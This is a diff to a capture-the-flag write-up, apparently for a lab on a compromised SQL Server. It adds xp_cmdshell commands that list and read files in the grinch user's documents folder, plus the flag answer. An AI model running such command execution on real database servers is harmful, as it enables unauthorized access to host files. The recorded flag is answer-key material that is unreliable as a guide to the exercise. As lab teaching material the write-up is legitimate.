@@ -64,9 +64,23 @@ Answer: `25000`
 
 There is a flag hidden in the grinch user's home directory. What are its contents?
 
+Commands:
+
+```
+1> xp_cmdshell 'dir C:\Users\grinch\Documents';
+2> go
+```
+
+```
+1> xp_cmdshell 'type C:\Users\grinch\Documents\flag.txt';
+2> go
+```
+
 | Dirlist | Flag |
 |:-:|---|
 | ![](https://github.com/AtomicNicos/knowledge-base/blob/main/writeup_resources/aoc3/day11/6.1.png?raw=true) | ![](https://github.com/AtomicNicos/knowledge-base/blob/main/writeup_resources/aoc3/day11/6.2.png?raw=true) |
+
+Answer: `THM{YjtKeUy2qT3v5dDH}`
 
 ### Question 7
 
